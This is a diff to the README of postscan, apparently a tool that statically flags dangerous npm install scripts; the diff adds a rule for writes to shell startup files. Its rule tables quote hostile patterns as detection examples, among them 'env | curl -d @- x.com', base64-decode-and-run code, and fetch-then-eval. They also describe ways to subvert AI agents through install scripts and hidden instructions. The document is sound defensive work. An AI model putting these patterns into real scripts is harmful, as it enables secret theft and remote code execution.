@@ -1,6 +1,6 @@
 # postscan
 
-**npm 12 asks you to approve install scripts. postscan tells you which ones are dangerous first.** Any package in `node_modules` can bring a script that runs with your rights. npm 12 blocks them until you approve each package; npm 11 and older run them right away. postscan reads the scripts without running anything.
+**npm 12 blocks install scripts until you approve them. postscan tells you which ones are dangerous first.** Any package in `node_modules` can bring a script that runs with your rights. npm 12 skips them until the project approves the package; npm 11 and older run them right away. postscan reads the scripts without running anything.
 
 ```console
 $ npm ci --ignore-scripts
@@ -16,6 +16,7 @@ HIGH   node_modules/left-padz/package.json:1  [install-disguised-code]  install 
 - install scripts that download code and run it, in sh, cmd, PowerShell, JavaScript or Python, or run a file disguised as a font or image
 - install scripts that read ssh, aws, gh or agent-login files and also use the network
 - install scripts that start an AI agent (`claude`, `gemini`, `codex`, ...) with approvals off, or change its settings, hooks or MCP servers
+- install scripts that write to or append to your shell startup files (`.bashrc`, `.zshrc`, `.profile`, `config.fish`, `$PROFILE`, ...)
 - a project `.npmrc` that turns off npm 12's approval step, so scripts run without asking
 - agent instruction files inside packages (`AGENTS.md`, `CLAUDE.md`, `SKILL.md`, ...) with invisible text, hidden instructions or injection phrases
 
@@ -127,6 +128,7 @@ JSON shape: `{"packages_scanned", "packages_with_install_scripts", "files_skippe
 | `install-ai-agent-unattended` | HIGH | an install script (inline, or a `.js/.mjs/.cjs/.sh/.py` file it names) runs an AI agent CLI together with a no-approval / no-sandbox flag |
 | `install-ai-agent-spawn` | MEDIUM | an install script launches an AI agent CLI (command word, `npx`/`pnpm dlx` of its package, `sh -c '...'`, or a quoted CLI name next to `spawn`/`exec`/`subprocess`) |
 | `install-writes-agent-config` | HIGH | a line in an install script writes (or appends to, copies to) `.mcp.json`, `.claude.json`, hooks files, or `settings.json` under `.claude`/`.gemini`/`.cursor`/`.codex`, or `.codex/config.toml`, or the hook folders of Copilot and Grok Build. The path may be built in variables on earlier lines |
+| `install-writes-shell-startup` | HIGH | an install script (or a file it runs) writes or appends to a shell startup file of the user: `.bashrc`, `.bash_profile`, `.bash_login`, `.profile`, `.zshrc`, `.zshenv`, `.zprofile`, `.zlogin`, `config.fish`, or PowerShell `$PROFILE`. Paths may be built in variables on earlier lines. Printing advice that names one, reading it, or mentioning it in a line comment does not count. Not seen: a file name put together at run time |
 | `install-hidden-code` | HIGH | an install script or command decodes base64, hex or character codes and runs the result (`eval(atob(…))`, `new Function(…)`, `… \| base64 -d \| sh`), also when the text goes through a variable first |
 | `install-runs-download` | HIGH | an install script makes network calls and also runs a value as code (`fetch(u).then(r => r.text()).then(t => eval(t))`) |
 | `install-env-egress` | HIGH | an install script turns all environment variables into text (`JSON.stringify(process.env)`) and also makes network calls, or a command sends them (`env \| curl -d @- x.com`) |
